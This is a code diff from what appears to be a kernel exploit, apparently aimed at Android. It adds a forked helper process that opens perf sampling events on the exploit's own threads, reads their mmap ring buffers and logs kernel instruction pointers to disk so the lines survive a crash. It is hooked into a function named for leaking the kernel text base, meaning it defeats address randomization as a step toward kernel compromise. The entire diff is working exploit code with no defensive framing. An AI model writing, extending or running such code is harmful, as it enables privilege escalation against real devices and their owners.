@@ -959,7 +959,108 @@ uint64_t slide_read_stext(void) {
              getpid(), (unsigned long long)stext);
   return stext;
 }
+/* perf helper child: cross-process ring owner (the only model that has
+ * ever delivered records on this kernel — perf/simpleperf always profile
+ * from a different process than the target). Opens events on the parent
+ * exploit's threads, owns the mmap rings, fsync's KIP lines to the
+ * inherited log. Survives parent crash until reboot; fsync'd lines
+ * survive the panic via F2FS. */
+static void slide_perf_helper_child(pid_t parent) {
+  static int tids[64];
+  static int fds[8];
+  static void *rings[8];
+  int nrings = 0;
+  long period = 5000;
+  {
+    const char *v = getenv("SLIDE_KIP_PERIOD");
+    if (v && *v) period = atol(v);
+    if (period < 100) period = 100;
+  }
+  /* wait for the parent's threads to exist */
+  char taskdir[64];
+  snprintf(taskdir, sizeof(taskdir), "/proc/%d/task", (int)parent);
+  for (int round = 0; round < 3000; round++) {
+    int ntid = 0;
+    DIR *d = opendir(taskdir);
+    if (d) {
+      struct dirent *de;
+      while ((de = readdir(d)) && ntid < 64) {
+        int t = atoi(de->d_name);
+        if (t > 0) tids[ntid++] = t;
+      }
+      closedir(d);
+    }
+    if (ntid >= 4) { /* waiter+owner+consumer+main are up */
+      for (int i = 0; i < ntid && nrings < 8; i++) {
+        int fd = slide_open_sampler_simpleperf((unsigned long)period, tids[i]);
+        if (fd < 0) continue;
+        void *rg = mmap(NULL, (1 + SAMPLER_RING_PAGES) * 4096,
+                        PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
+        if (rg == MAP_FAILED) {
+          close(fd);
+          continue;
+        }
+        syscall(SYS_ioctl, fd, 0x2400 /* ENABLE */);
+        fds[nrings] = fd;
+        rings[nrings] = rg;
+        nrings++;
+      }
+      break;
+    }
+    usleep(1000);
+  }
+  pr_info("slide perf-helper rings=%d parent=%d\n", nrings, (int)parent);
+  fflush(stdout); fsync(STDOUT_FILENO);
+  char line[64];
+  for (;;) {
+    int wrote = 0;
+    for (int r = 0; r < nrings; r++) {
+      volatile uint64_t *headp = (volatile uint64_t *)((char *)rings[r] + 0x50);
+      volatile uint64_t *tailp = (volatile uint64_t *)((char *)rings[r] + 0x58);
+      uint64_t data_off = *(volatile uint64_t *)((char *)rings[r] + 0x60);
+      if (!data_off || data_off > 0x100000) data_off = 4096;
+      uint64_t mask = (SAMPLER_RING_PAGES * 4096) - 1;
+      while (*tailp != *headp) {
+        uint64_t tail = *tailp;
+        if (tail > *headp) break;
+        const unsigned char *rec = (unsigned char *)rings[r] + data_off + (tail & mask);
+        unsigned size = *(unsigned short *)(rec + 6);
+        if (size < 8 || (tail & mask) + size > (SAMPLER_RING_PAGES * 4096)) {
+          *tailp = *headp;
+          break;
+        }
+        unsigned type = *(unsigned *)(rec + 0);
+        if (type == 9 && size >= 24) {
+          uint64_t ip = *(uint64_t *)(rec + 8);
+          int stid = *(int *)(rec + 16);
+          if (ip > 0xffffff8000000000) {
+            int n = snprintf(line, sizeof(line), "slide KIP tid=%d %016llx\n",
+                             stid, (unsigned long long)ip);
+            fwrite(line, 1, n, stdout);
+            wrote++;
+          }
+        }
+        *tailp = tail + size;
+      }
+    }
+    if (wrote) {
+      fflush(stdout);
+      fsync(STDOUT_FILENO);
+    }
+    usleep(20000);
+  }
+  _exit(0);
+}
+
 uint64_t slide_child_leak_stext(void) {
+  {
+    pid_t helper = fork();
+    if (helper == 0) {
+      slide_perf_helper_child(getppid());
+      _exit(0);
+    }
+    pr_info("slide perf-helper pid=%d\n", (int)helper);
+  }
   pthread_t waiter;
   pthread_t owner;
   pthread_t consumer;
